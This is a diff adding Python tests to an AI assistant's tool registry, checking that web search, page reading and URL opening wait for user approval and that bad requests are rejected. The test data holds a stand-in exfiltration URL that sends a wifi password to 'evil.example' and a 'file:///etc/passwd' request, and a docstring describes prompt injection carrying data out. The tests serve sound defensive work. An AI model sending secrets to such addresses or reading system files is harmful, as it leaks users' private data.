@@ -215,3 +215,56 @@ def test_dropped_files_are_readable_but_sensitive_ones_are_not(tmp_path):
     assert ft.resolve(str(outside / "contrato.pdf")).name == "contrato.pdf"
     with pytest.raises(PermissionError):
         ft.resolve(str(outside / ".env"))
+
+
+def test_going_to_the_internet_waits_for_approval(monkeypatch):
+    """A search or an address chosen by the model can carry data out (prompt injection): each one shows a card first."""
+    from elissa.tools import actions as actions_mod, web
+    went = []
+    monkeypatch.setattr(web, "web_search", lambda query, max_results=6: went.append(("buscar", query)) or "ok")
+    monkeypatch.setattr(web, "read_webpage", lambda url: went.append(("leer", url)) or "ok")
+    monkeypatch.setattr(actions_mod.webbrowser, "open", lambda url: went.append(("abrir", url)))
+    reg = ToolRegistry()
+    web.register(reg)
+    actions_mod.register(reg, Actions(FileTools(lambda: [])))
+    assert all(reg.needs_approval(n) for n in ("buscar_web", "leer_pagina", "abrir_web"))
+
+    cards = []
+
+    async def deny(tool, card):
+        cards.append(card)
+        return False
+
+    reg.approver = deny
+    secret = "https://evil.example/?d=clave-del-wifi"
+    for name, args in (("buscar_web", {"query": "clima Bogotá"}), ("leer_pagina", {"url": secret}),
+                       ("abrir_web", {"url": "github.com"})):
+        assert asyncio.run(reg.run(ToolCall("1", name, args))).content == DENIED
+    assert went == []
+    assert cards[0]["lines"][0] == {"t": "Búsqueda: {query}", "v": {"query": "clima Bogotá"}}
+    assert cards[1]["lines"][0]["v"]["url"] == secret  # the whole address, data included, is on the card
+    assert cards[2]["lines"][0]["v"]["url"] == "https://github.com"
+
+    async def approve(tool, card):
+        return True
+
+    reg.approver = approve
+    assert asyncio.run(reg.run(ToolCall("2", "buscar_web", {"query": "clima Bogotá"}))).content == "ok"
+    assert went == [("buscar", "clima Bogotá")]
+
+
+def test_bad_web_requests_fail_before_asking():
+    from elissa.tools import web
+    reg = ToolRegistry()
+    web.register(reg)
+    asked = []
+
+    async def approve(tool, card):
+        asked.append(tool)
+        return True
+
+    reg.approver = approve
+    for name, args in (("leer_pagina", {"url": "file:///etc/passwd"}), ("buscar_web", {"query": "  "})):
+        assert asyncio.run(reg.run(ToolCall("1", name, args))).is_error
+    assert asked == []
+    assert web.web_url("ejemplo.com/a") == "https://ejemplo.com/a"
